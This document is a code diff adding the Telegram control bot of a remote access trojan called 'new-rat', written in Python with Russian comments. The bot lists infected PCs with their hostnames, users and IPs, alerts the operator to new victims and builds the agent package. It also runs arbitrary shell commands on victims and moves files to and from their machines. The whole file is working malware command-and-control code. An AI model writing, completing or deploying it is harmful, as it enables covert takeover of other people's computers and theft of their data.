@@ -1,0 +1,301 @@
+"""Telegram-бот: список ПК, задачи, история, сборка."""
+import asyncio
+import base64
+import html
+import json
+import time
+
+from aiogram import Bot as TG, F
+from aiogram.filters import Command, CommandStart
+from aiogram.types import BufferedInputFile, InlineKeyboardButton, InlineKeyboardMarkup, Message, CallbackQuery
+
+from . import builder, config, store
+
+PAGE = 8
+
+
+def short(s: str, n: int = 30) -> str:
+    return s if len(s) <= n else s[: n - 1] + "…"
+
+
+def human_age(ts: int) -> str:
+    delta = int(time.time()) - ts
+    if delta < 60:
+        return f"{delta}с"
+    if delta < 3600:
+        return f"{delta // 60}м"
+    if delta < 86400:
+        return f"{delta // 3600}ч"
+    return f"{delta // 86400}д"
+
+
+def mark(last_seen: int) -> str:
+    return "🟢" if store.is_online(last_seen) else "⚪"
+
+
+def btn(text: str, data: str) -> InlineKeyboardButton:
+    return InlineKeyboardButton(text=text, callback_data=data)
+
+
+class Bot:
+    """Панель управления ПК и сборка агента."""
+
+    def __init__(self, tg: TG):
+        self.tg = tg
+
+    # ---------- клавиатуры ----------
+
+    def menu(self) -> InlineKeyboardMarkup:
+        return InlineKeyboardMarkup(inline_keyboard=[[
+            btn("🖥 Список ПК", "list:0"),
+            btn("📦 Собрать агент", "build"),
+        ]])
+
+    def agents_kb(self, rows, page: int, total: int) -> InlineKeyboardMarkup:
+        kb = [[btn(f"{mark(r['last_seen'])} {short(r['hostname'])} · {short(r['username'], 18)} · {r['id']}", f"pc:{r['id']}")]
+              for r in rows]
+        nav = []
+        if page > 0:
+            nav.append(btn("←", f"list:{page - 1}"))
+        if (page + 1) * PAGE < total:
+            nav.append(btn("→", f"list:{page + 1}"))
+        nav.append(btn("⬅ Меню", "menu"))
+        kb.append(nav)
+        return InlineKeyboardMarkup(inline_keyboard=kb)
+
+    def agent_kb(self, aid: str) -> InlineKeyboardMarkup:
+        return InlineKeyboardMarkup(inline_keyboard=[
+            [btn("💻 Shell", f"sh:{aid}"), btn("ℹ️ Инфо", f"info:{aid}")],
+            [btn("🏠 PWD", f"pwd:{aid}"), btn("📂 LS", f"path:{aid}")],
+            [btn("⬇️ Скачать", f"dl:{aid}"), btn("⬆️ Загрузить", f"ul:{aid}")],
+            [btn("📜 История", f"hist:{aid}")],
+        ])
+
+    # ---------- служебное ----------
+
+    async def notify_new_agent(self, chat_id: int, agent) -> None:
+        await self.tg.send_message(
+            chat_id,
+            "🆕 <b>Новый ПК</b>\n"
+            f"<code>{html.escape(agent['id'])}</code>\n"
+            f"{html.escape(agent['hostname'])} · {html.escape(agent['username'])}\n{agent['ip']}",
+            reply_markup=InlineKeyboardMarkup(inline_keyboard=[[btn("Открыть", f"pc:{agent['id']}")]]),
+        )
+
+    def _cid(self, cq: CallbackQuery) -> str:
+        return cq.data.split(":", 1)[1]
+
+    async def agent_or_alert(self, cq: CallbackQuery):
+        agent = await store.get_agent(self._cid(cq))
+        if agent is None:
+            await cq.answer("Нет такого ПК", show_alert=True)
+        return agent
+
+    async def agent_text(self, agent) -> str:
+        return (
+            f"{mark(agent['last_seen'])} <b>{html.escape(agent['hostname'])}</b> @ <code>{agent['id']}</code>\n"
+            f"👤 {html.escape(agent['username'])}\n"
+            f"💬 {short(agent['ip'], 40)} · v{agent['version']}\n"
+            f"👁 {human_age(agent['last_seen'])} назад"
+        )
+
+    async def run_task(self, target, agent_id: str, cmd: str, args=None, label: str | None = None) -> None:
+        task_id = await store.enqueue(agent_id, cmd, args)
+        for _ in range(15):
+            await asyncio.sleep(2)
+            task = await store.get_task(task_id)
+            if task and task["status"] in {"done", "error"}:
+                await self.show_result(target, task, label)
+                return
+        await target.answer("⌛ ПК не ответил за 30с")
+
+    async def show_result(self, target, task, label: str | None) -> None:
+        head = f"<b>{html.escape(label or task['cmd'])}</b>\n"
+        if task["status"] == "error":
+            await target.answer(head + "❌ " + html.escape(task["error"] or ""))
+            return
+        text = task["output"] or ""
+        try:
+            parsed = json.loads(text)
+            if isinstance(parsed, list):
+                text = "\n".join(
+                    x.get("name", "") + ("/" if x.get("dir") else "") if isinstance(x, dict) else str(x)
+                    for x in parsed
+                )
+            elif isinstance(parsed, str):
+                text = parsed
+            else:
+                text = json.dumps(parsed, ensure_ascii=False, indent=2)
+        except (ValueError, TypeError):
+            pass
+        await target.answer(head + f"<pre>{html.escape(text[:3500]) or '(пусто)'}</pre>")
+
+    # ---------- обработчики ----------
+
+    async def cmd_start(self, msg: Message) -> None:
+        total = await store.count_agents()
+        online = sum(1 for a in await store.list_agents(0) if store.is_online(a["last_seen"]))
+        await msg.answer(f"🐀 <b>new-rat</b>\n🟢 {online} / {total} ПК", reply_markup=self.menu())
+
+    async def cmd_list(self, msg: Message) -> None:
+        await msg.answer("Выбери ПК", reply_markup=self.agents_kb(await store.list_agents(0, PAGE, 0), 0, await store.count_agents()))
+
+    async def cb_menu(self, cq: CallbackQuery) -> None:
+        await cq.message.edit_text(f"🐀 <b>new-rat</b>\nПК: {await store.count_agents()}", reply_markup=self.menu())
+
+    async def cb_list(self, cq: CallbackQuery) -> None:
+        page = int(cq.data.split(":")[1])
+        total = await store.count_agents()
+        rows = await store.list_agents(0, PAGE, page * PAGE)
+        text = f"🖥 <b>ПК {page * PAGE + 1}–{page * PAGE + len(rows)} из {total}</b>" if rows else "🖥 ПК нет"
+        await cq.message.edit_text(text, reply_markup=self.agents_kb(rows, page, total))
+
+    async def cb_build(self, cq: CallbackQuery) -> None:
+        await cq.message.edit_text("📦 Собираю…")
+        try:
+            data = await builder.build_zip()
+        except builder.BuildError as exc:
+            await cq.message.edit_text(f"❌ {html.escape(str(exc))}", reply_markup=self.menu())
+            return
+        await cq.message.answer_document(
+            BufferedInputFile(data, filename="new-rat-agent.zip"),
+            caption=f"Конфиг: {html.escape(config.PUBLIC_URL)}",
+        )
+        await cq.message.delete()
+
+    async def cb_pc(self, cq: CallbackQuery) -> None:
+        agent = await self.agent_or_alert(cq)
+        if agent:
+            await cq.message.edit_text(await self.agent_text(agent), reply_markup=self.agent_kb(agent["id"]))
+
+    async def cb_info(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "info")
+
+    async def cb_pwd(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "pwd")
+
+    async def cb_hist(self, cq: CallbackQuery) -> None:
+        rows = await store.history(self._cid(cq))
+        if not rows:
+            await cq.answer("История пуста", show_alert=True)
+            return
+        state = {"done": "✅", "error": "❌"}
+        lines = [f"{state.get(t['status'], '⌛')} {t['cmd']} {html.escape((t['args'] or '')[:40])}" for t in rows]
+        await cq.message.answer("<b>История</b>\n" + "\n".join(lines[:12]))
+
+    async def cb_shell(self, cq: CallbackQuery) -> None:
+        agent = await self.agent_or_alert(cq)
+        if agent is None:
+            return
+        await cq.answer()
+        await cq.message.answer(f"💻 Следующее сообщение выполнится на <code>{html.escape(agent['hostname'])}</code>")
+
+    async def cb_path(self, cq: CallbackQuery) -> None:
+        if await self.agent_or_alert(cq) is None:
+            return
+        await cq.answer()
+        await cq.message.answer("📂 Путь каталога (пусто = текущий)")
+
+    async def cb_download(self, cq: CallbackQuery) -> None:
+        if await self.agent_or_alert(cq) is None:
+            return
+        await cq.answer()
+        await cq.message.answer("⬇️ Путь файла")
+
+    async def cb_upload(self, cq: CallbackQuery) -> None:
+        if await self.agent_or_alert(cq) is None:
+            return
+        await cq.answer()
+        await cq.message.answer("⬆️ Пришли документ — запишется в CWD")
+
+    # ---------- текстовые формы (активный ПК задаёт callback) ----------
+
+    async def on_shell(self, msg: Message) -> None:
+        if msg.text is None:
+            return
+        agent_id = MS.agent
+        if not agent_id:
+            await msg.answer("Открой ПК: /menu")
+            return
+        await self.run_task(msg, agent_id, "shell", msg.text, label=msg.text)
+
+    async def on_path(self, msg: Message) -> None:
+        agent_id = MS.agent
+        if not agent_id:
+            await msg.answer("Открой ПК: /menu")
+            return
+        await self.run_task(msg, agent_id, "ls", msg.text, label=f"ls {msg.text}")
+
+    async def on_download(self, msg: Message) -> None:
+        agent_id = MS.agent
+        if not agent_id:
+            await msg.answer("Открой ПК: /menu")
+            return
+        await self.run_task(msg, agent_id, "download", msg.text, label=msg.text[:60])
+        task = await store.history(agent_id, 1)
+        if task and task[0]["cmd"] == "download" and task[0]["status"] == "done":
+            try:
+                payload = json.loads(task[0]["output"] or "{}")
+                data = base64.b64decode(payload.get("data", ""))
+                await msg.answer_document(BufferedInputFile(data, filename=payload.get("name", "file")))
+            except (ValueError, KeyError):
+                pass
+
+    async def on_upload(self, msg: Message) -> None:
+        agent_id = MS.agent
+        if not agent_id:
+            await msg.answer("Открой ПК: /menu")
+            return
+        if not msg.document:
+            await msg.answer("Это не документ")
+            return
+        data = await self.tg.download(msg.document)
+        payload = base64.b64encode(data.read()).decode()
+        await self.run_task(msg, agent_id, "upload", [msg.document.file_name, payload], label=msg.document.file_name)
+
+
+class _Session:
+    """Активный ПК для текстовых сообщений (один оператор)."""
+
+    def __init__(self) -> None:
+        self.agent: str | None = None
+
+
+MS = _Session()
+
+
+def build_router(bot: Bot):
+    from aiogram import Router
+
+    r = Router()
+    r.message(CommandStart())(bot.cmd_start)
+    r.message(Command("menu"))(bot.cmd_start)
+    r.message(Command("list"))(bot.cmd_list)
+    r.callback_query(F.data == "menu")(bot.cb_menu)
+    r.callback_query(F.data.startswith("list:"))(bot.cb_list)
+    r.callback_query(F.data == "build")(bot.cb_build)
+    r.callback_query(F.data.startswith("pc:"))(bot.cb_pc)
+    r.callback_query(F.data.startswith("info:"))(bot.cb_info)
+    r.callback_query(F.data.startswith("pwd:"))(bot.cb_pwd)
+    r.callback_query(F.data.startswith("hist:"))(bot.cb_hist)
+    r.callback_query(F.data.startswith("sh:"))(bot.cb_shell)
+    r.callback_query(F.data.startswith("path:"))(bot.cb_path)
+    r.callback_query(F.data.startswith("dl:"))(bot.cb_download)
+    r.callback_query(F.data.startswith("ul:"))(bot.cb_upload)
+    return r
+
+
+def attach(bot: Bot) -> None:
+    """Сохраняет активный ПК для текстовых форм по нажатию кнопки."""
+
+    orig = bot.agent_or_alert
+
+    async def wrapped(cq: CallbackQuery):
+        agent = await orig(cq)
+        if agent is not None:
+            MS.agent = agent["id"]
+        return agent
+
+    bot.agent_or_alert = wrapped
